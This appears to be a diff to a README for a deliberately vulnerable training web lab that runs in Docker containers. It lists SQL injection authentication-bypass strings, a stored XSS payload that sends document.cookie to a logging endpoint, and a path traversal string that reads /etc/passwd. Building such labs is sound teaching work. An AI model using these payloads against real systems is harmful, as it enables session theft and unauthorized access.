@@ -14,11 +14,14 @@ The project includes three Docker containers:
 
 - **SQL Injection (SQLi)**: Allows bypassing authentication using inputs like:
   - `' OR '1'='1`
-  - `' UNION SELECT NULL, 'admin'--`
+  - `' OR 1=1--`
+  - `' OR 1=1 LIMIT 1 OFFSET 1--` (to target a second user)
 - **Stored Cross-Site Scripting (XSS)**: Allows injecting scripts through the bug report system, e.g.:
   - `<script>fetch('http://localhost:8000/log?cookie='+document.cookie);</script>`
 - **Path Traversal**: Exploit a flaw in `note.php` that allows reading arbitrary files by manipulating the filename:
   - `../../../../etc/passwd`
+
+TODO ADD OTHER EXAMPLES
 
 ## Features
 
@@ -40,7 +43,6 @@ The project includes three Docker containers:
 | `make up`                 | Builds and starts `vuln_web` and `proxy`              |
 | `make interactive-attack`| Starts the attacker container with interactive CLI     |
 | `make down`               | Stops all containers and deletes volumes + notes      |
-| `make logs`               | Streams logs from all running containers              |
 | `make restart`            | Restarts everything from a clean state                |
 | `make enable-filters`     | Enables SQLi, XSS, and path traversal filters         |
 | `make disable-filters`    | Disables all security filters                         |
